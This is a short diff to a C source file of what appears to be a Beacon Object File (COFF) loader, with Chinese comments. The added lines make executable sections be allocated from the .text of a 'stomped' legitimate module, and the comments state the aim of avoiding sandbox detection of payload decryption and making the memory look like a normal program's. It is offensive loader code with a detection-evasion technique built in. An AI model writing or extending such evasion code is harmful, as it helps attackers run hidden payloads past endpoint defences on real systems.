@@ -1,6 +1,7 @@
 #include "bof_loader.h"
 #include "ProcLoader.h"
 #include "utils.h"
+#include "Stomper.h"
 #include "Boffer.h"
 #include "Syscalls.h"
 
@@ -206,7 +207,14 @@ bool AllocateSections(unsigned char* coffFile, COF_HEADER* pHeader, PCHAR* mapSe
 		   "RW -> RX 变更"（把非镜像内存改成可执行）比"直接申请可执行内存"更容易被沙箱判为
 		   运行时代码生成/载荷解密。数据段保持 RW（不需要执行权限）。 */
 		DWORD prot = (pSection->Characteristics & IMAGE_SCN_MEM_EXECUTE) ? PAGE_EXECUTE_READWRITE : PAGE_READWRITE;
-		mapSections[i] = (char*)ApiWin->VirtualAlloc(NULL, pSection->SizeOfRawData, MEM_COMMIT | MEM_RESERVE, prot);
+
+		/* 可执行段优先从"被踩踏的合法模块"的 .text 里切（仅 USE_MODULE_STOMPING 生效），
+		   切不到再退回私有 VirtualAlloc —— 行为不变，只是内存归属更像正常程序。 */
+		mapSections[i] = NULL;
+		if (pSection->Characteristics & IMAGE_SCN_MEM_EXECUTE)
+			mapSections[i] = (char*)StompAlloc(pSection->SizeOfRawData);
+		if (!mapSections[i])
+			mapSections[i] = (char*)ApiWin->VirtualAlloc(NULL, pSection->SizeOfRawData, MEM_COMMIT | MEM_RESERVE, prot);
 		if (!mapSections[i] && pSection->SizeOfRawData)
 			return FALSE;
 		
